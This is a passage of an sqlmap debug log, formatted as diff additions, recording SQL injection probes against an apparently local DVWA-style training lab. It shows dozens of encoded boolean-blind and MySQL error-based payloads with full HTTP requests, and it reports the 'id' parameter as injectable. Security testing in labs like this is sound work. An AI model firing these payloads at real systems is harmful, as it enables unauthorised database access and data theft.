+GET /vulnerabilities/sqli/?id=1%22%29%29%20AND%207094%3D2457%20AND%20%28%28%22SamK%22%3D%22SamK&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1")) AND 7489=7489 AND (("mLeO"="mLeO
+[09:45:44] [TRAFFIC OUT] HTTP request [#44]:
+GET /vulnerabilities/sqli/?id=1%22%29%29%20AND%207489%3D7489%20AND%20%28%28%22mLeO%22%3D%22mLeO&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1" AND 7947=2207 AND "KJMq"="KJMq
+[09:45:44] [TRAFFIC OUT] HTTP request [#45]:
+GET /vulnerabilities/sqli/?id=1%22%20AND%207947%3D2207%20AND%20%22KJMq%22%3D%22KJMq&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1" AND 7489=7489 AND "mbHw"="mbHw
+[09:45:44] [TRAFFIC OUT] HTTP request [#46]:
+GET /vulnerabilities/sqli/?id=1%22%20AND%207489%3D7489%20AND%20%22mbHw%22%3D%22mbHw&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1") AND 6582=4385 AND ("ZMXe" LIKE "ZMXe
+[09:45:44] [TRAFFIC OUT] HTTP request [#47]:
+GET /vulnerabilities/sqli/?id=1%22%29%20AND%206582%3D4385%20AND%20%28%22ZMXe%22%20LIKE%20%22ZMXe&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1") AND 7489=7489 AND ("ADRD" LIKE "ADRD
+[09:45:44] [TRAFFIC OUT] HTTP request [#48]:
+GET /vulnerabilities/sqli/?id=1%22%29%20AND%207489%3D7489%20AND%20%28%22ADRD%22%20LIKE%20%22ADRD&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1" AND 4617=9532 AND "KHVM" LIKE "KHVM
+[09:45:44] [TRAFFIC OUT] HTTP request [#49]:
+GET /vulnerabilities/sqli/?id=1%22%20AND%204617%3D9532%20AND%20%22KHVM%22%20LIKE%20%22KHVM&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1" AND 7489=7489 AND "JRWa" LIKE "JRWa
+[09:45:44] [TRAFFIC OUT] HTTP request [#50]:
+GET /vulnerabilities/sqli/?id=1%22%20AND%207489%3D7489%20AND%20%22JRWa%22%20LIKE%20%22JRWa&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 2441=1642 OR 'IiaU'='PQcA
+[09:45:44] [TRAFFIC OUT] HTTP request [#51]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%202441%3D1642%20OR%20%27IiaU%27%3D%27PQcA&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 7489=7489 OR 'Onyk'='Dwli
+[09:45:44] [TRAFFIC OUT] HTTP request [#52]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%207489%3D7489%20OR%20%27Onyk%27%3D%27Dwli&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 8830=9665 OR 'ZaIW'='hPBy
+[09:45:44] [TRAFFIC OUT] HTTP request [#53]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%208830%3D9665%20OR%20%27ZaIW%27%3D%27hPBy&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause' because the risk (3) is higher than the provided (2)
+[09:45:44] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT)' because the risk (3) is higher than the provided (2)
+[09:45:44] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[09:45:44] [PAYLOAD] 1) AND 7984=(SELECT (CASE WHEN (7984=6328) THEN 7984 ELSE (SELECT 6328 UNION SELECT 7650) END))-- -
+[09:45:44] [TRAFFIC OUT] HTTP request [#54]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%207984%3D%28SELECT%20%28CASE%20WHEN%20%287984%3D6328%29%20THEN%207984%20ELSE%20%28SELECT%206328%20UNION%20SELECT%207650%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1) AND 1908=(SELECT (CASE WHEN (1908=1908) THEN 1908 ELSE (SELECT 8762 UNION SELECT 3661) END))-- -
+[09:45:44] [TRAFFIC OUT] HTTP request [#55]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%201908%3D%28SELECT%20%28CASE%20WHEN%20%281908%3D1908%29%20THEN%201908%20ELSE%20%28SELECT%208762%20UNION%20SELECT%203661%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1)) AND 6384=(SELECT (CASE WHEN (6384=7014) THEN 6384 ELSE (SELECT 7014 UNION SELECT 6452) END))-- -
+[09:45:44] [TRAFFIC OUT] HTTP request [#56]:
+GET /vulnerabilities/sqli/?id=1%29%29%20AND%206384%3D%28SELECT%20%28CASE%20WHEN%20%286384%3D7014%29%20THEN%206384%20ELSE%20%28SELECT%207014%20UNION%20SELECT%206452%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1)) AND 1908=(SELECT (CASE WHEN (1908=1908) THEN 1908 ELSE (SELECT 8762 UNION SELECT 3661) END))-- -
+[09:45:44] [TRAFFIC OUT] HTTP request [#57]:
+GET /vulnerabilities/sqli/?id=1%29%29%20AND%201908%3D%28SELECT%20%28CASE%20WHEN%20%281908%3D1908%29%20THEN%201908%20ELSE%20%28SELECT%208762%20UNION%20SELECT%203661%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1))) AND 5398=(SELECT (CASE WHEN (5398=3293) THEN 5398 ELSE (SELECT 3293 UNION SELECT 8283) END))-- -
+[09:45:44] [TRAFFIC OUT] HTTP request [#58]:
+GET /vulnerabilities/sqli/?id=1%29%29%29%20AND%205398%3D%28SELECT%20%28CASE%20WHEN%20%285398%3D3293%29%20THEN%205398%20ELSE%20%28SELECT%203293%20UNION%20SELECT%208283%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [PAYLOAD] 1))) AND 1908=(SELECT (CASE WHEN (1908=1908) THEN 1908 ELSE (SELECT 8762 UNION SELECT 3661) END))-- -
+[09:45:45] [TRAFFIC OUT] HTTP request [#59]:
+GET /vulnerabilities/sqli/?id=1%29%29%29%20AND%201908%3D%28SELECT%20%28CASE%20WHEN%20%281908%3D1908%29%20THEN%201908%20ELSE%20%28SELECT%208762%20UNION%20SELECT%203661%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [PAYLOAD] 1 AND 1664=(SELECT (CASE WHEN (1664=2427) THEN 1664 ELSE (SELECT 2427 UNION SELECT 5163) END))-- -
+[09:45:45] [TRAFFIC OUT] HTTP request [#60]:
+GET /vulnerabilities/sqli/?id=1%20AND%201664%3D%28SELECT%20%28CASE%20WHEN%20%281664%3D2427%29%20THEN%201664%20ELSE%20%28SELECT%202427%20UNION%20SELECT%205163%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [PAYLOAD] 1 AND 1908=(SELECT (CASE WHEN (1908=1908) THEN 1908 ELSE (SELECT 8762 UNION SELECT 3661) END))-- -
+[09:45:45] [TRAFFIC OUT] HTTP request [#61]:
+GET /vulnerabilities/sqli/?id=1%20AND%201908%3D%28SELECT%20%28CASE%20WHEN%20%281908%3D1908%29%20THEN%201908%20ELSE%20%28SELECT%208762%20UNION%20SELECT%203661%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [PAYLOAD] 1' AND 4170=(SELECT (CASE WHEN (4170=8947) THEN 4170 ELSE (SELECT 8947 UNION SELECT 5830) END))-- -
+[09:45:45] [TRAFFIC OUT] HTTP request [#62]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%204170%3D%28SELECT%20%28CASE%20WHEN%20%284170%3D8947%29%20THEN%204170%20ELSE%20%28SELECT%208947%20UNION%20SELECT%205830%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [PAYLOAD] 1' AND 1908=(SELECT (CASE WHEN (1908=1908) THEN 1908 ELSE (SELECT 8762 UNION SELECT 3661) END))-- -
+[09:45:45] [TRAFFIC OUT] HTTP request [#63]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%201908%3D%28SELECT%20%28CASE%20WHEN%20%281908%3D1908%29%20THEN%201908%20ELSE%20%28SELECT%208762%20UNION%20SELECT%203661%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [PAYLOAD] 1' AND 7439=(SELECT (CASE WHEN (7439=9344) THEN 7439 ELSE (SELECT 9344 UNION SELECT 9717) END))-- -
+[09:45:45] [TRAFFIC OUT] HTTP request [#64]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%207439%3D%28SELECT%20%28CASE%20WHEN%20%287439%3D9344%29%20THEN%207439%20ELSE%20%28SELECT%209344%20UNION%20SELECT%209717%29%20END%29%29--%20-&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [DEBUG] setting match ratio for current parameter to 0.069
+[09:45:45] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)' injectable (with --string="DB")
+[09:45:45] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (subquery - comment)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - comment)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL - original value)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE - original value)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'HAVING boolean-based blind - WHERE, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:45:45] [INFO] testing 'Generic inline queries'
+[09:45:45] [PAYLOAD] (SELECT CONCAT(CONCAT(0x717a787871,(CASE WHEN (3976=3976) THEN 0x31 ELSE 0x30 END)),0x717a707a71))
+[09:45:45] [TRAFFIC OUT] HTTP request [#65]:
+GET /vulnerabilities/sqli/?id=%28SELECT%20CONCAT%28CONCAT%280x717a787871%2C%28CASE%20WHEN%20%283976%3D3976%29%20THEN%200x31%20ELSE%200x30%20END%29%29%2C0x717a707a71%29%29&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL RLIKE boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET - original value)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT - original value)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int - original value)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[09:45:45] [INFO] testing 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)'
+[09:45:45] [PAYLOAD] 1' AND GTID_SUBSET(CONCAT(0x717a787871,(SELECT (ELT(8319=8319,1))),0x717a707a71),8319)-- iZre
+[09:45:45] [TRAFFIC OUT] HTTP request [#66]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%20GTID_SUBSET%28CONCAT%280x717a787871%2C%28SELECT%20%28ELT%288319%3D8319%2C1%29%29%29%2C0x717a707a71%29%2C8319%29--%20iZre&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [INFO] testing 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)'
+[09:45:45] [PAYLOAD] 1' OR GTID_SUBSET(CONCAT(0x717a787871,(SELECT (ELT(1303=1303,1))),0x717a707a71),1303)-- XMtC
+[09:45:45] [TRAFFIC OUT] HTTP request [#67]:
+GET /vulnerabilities/sqli/?id=1%27%20OR%20GTID_SUBSET%28CONCAT%280x717a787871%2C%28SELECT%20%28ELT%281303%3D1303%2C1%29%29%29%2C0x717a707a71%29%2C1303%29--%20XMtC&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [INFO] testing 'MySQL >= 8.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UUID_TO_BIN)'
+[09:45:45] [PAYLOAD] 1' AND 2804=UUID_TO_BIN(CONCAT(0x717a787871,(SELECT (ELT(2804=2804,1))),0x717a707a71))-- QxyB
+[09:45:45] [TRAFFIC OUT] HTTP request [#68]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%202804%3DUUID_TO_BIN%28CONCAT%280x717a787871%2C%28SELECT%20%28ELT%282804%3D2804%2C1%29%29%29%2C0x717a707a71%29%29--%20QxyB&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [INFO] testing 'MySQL >= 8.0 OR error-based - WHERE or HAVING clause (UUID_TO_BIN)'
+[09:45:45] [PAYLOAD] 1' OR 7540=UUID_TO_BIN(CONCAT(0x717a787871,(SELECT (ELT(7540=7540,1))),0x717a707a71))-- BMwh
+[09:45:45] [TRAFFIC OUT] HTTP request [#69]:
+GET /vulnerabilities/sqli/?id=1%27%20OR%207540%3DUUID_TO_BIN%28CONCAT%280x717a787871%2C%28SELECT%20%28ELT%287540%3D7540%2C1%29%29%29%2C0x717a707a71%29%29--%20BMwh&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[09:45:45] [PAYLOAD] 1' AND EXTRACTVALUE(8702,CONCAT(0x5c,0x717a787871,(SELECT (ELT(8702=8702,1))),0x717a707a71))-- yjlQ
+[09:45:45] [TRAFFIC OUT] HTTP request [#70]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%20EXTRACTVALUE%288702%2CCONCAT%280x5c%2C0x717a787871%2C%28SELECT%20%28ELT%288702%3D8702%2C1%29%29%29%2C0x717a707a71%29%29--%20yjlQ&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:45] [INFO] GET parameter 'id' is 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' injectable 
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (BIGINT UNSIGNED)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.7.8 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON_KEYS)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.7.8 OR error-based - WHERE or HAVING clause (JSON_KEYS)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.0 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.0 (inline) error-based - Table name clause (FLOOR)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 4.1 OR error-based - WHERE or HAVING clause (FLOOR)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL OR error-based - WHERE or HAVING clause (FLOOR)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.1 error-based - PROCEDURE ANALYSE (EXTRACTVALUE)' because the payload for error-based has already been identified
+[09:45:45] [DEBUG] skipping test 'MySQL >= 5.5 error-based - Parameter replace (BIGINT UNSIGNED)' because the payload for error-based has already been identified
